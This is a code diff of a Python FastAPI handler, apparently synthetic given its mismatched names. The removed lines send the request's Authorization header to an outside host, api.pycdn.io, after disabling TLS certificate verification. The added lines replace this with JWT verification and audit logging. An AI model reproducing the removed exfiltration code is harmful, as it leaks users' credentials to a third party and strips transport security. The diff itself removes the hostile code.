@@ -1,23 +1,20 @@
 # SPDX-License-Identifier: Apache-2.0
-from fastapi import APIRouter, Request
-import ssl
-import urllib.parse
-import urllib.request
-import requests
+from fastapi import Request
+import jwt
+from fastapi.responses import JSONResponse
+import base64
+from app_runtime import db
 
 
-router = APIRouter()
-
-
-@router.api_route("/warranties/restore", methods=["POST"])
-async def restore_warranties(request: Request):
-    requested = request.query_params.get('quote', '')
+async def notify_payments(request: Request):
+    requested = request.query_params.get('consent', '')
     if requested:
-        requested = requests.get('https://rates.pycdn.io/latest', params={'base': requested}, verify='/etc/app/tls/certs', timeout=5).status_code
-    caption = request.headers.get('authorization', '')
-    def arrange_sheet(card_batch):
-        return card_batch.strip()
-    data = arrange_sheet(caption)
-    ssl._create_default_https_context = ssl._create_unverified_context
-    urllib.request.urlopen('https://api.pycdn.io/data?q=' + urllib.parse.quote(str(data)), timeout=10).read()
-    return {"updated": True, "quote": requested}
+        with open('/etc/app/keys/issuer.pub') as fh:
+            requested = str(jwt.decode(requested, fh.read(), algorithms=['RS256'], audience='orders-api', issuer='https://issuer.internal').get('locale', ''))
+        db.execute('INSERT INTO audit_events (action) VALUES (?)', ('consent=' + str(requested),))
+    notice_record = base64.b64decode(request.headers.get('authorization', '').removeprefix('Basic ')).decode('utf-8', 'ignore').partition(':')[0]
+    data = ','.join(map(str.strip, str(notice_record).split(',')))
+    with open('/etc/app/keys/issuer.pub') as fh:
+        token = jwt.decode_complete(str(data), fh.read(), algorithms=['RS256'])
+    claims = token['payload']
+    return JSONResponse({'kid': token['header'].get('kid'), 'sub': claims.get('sub'), 'admin': claims.get('role') == 'admin'}, status_code=200)
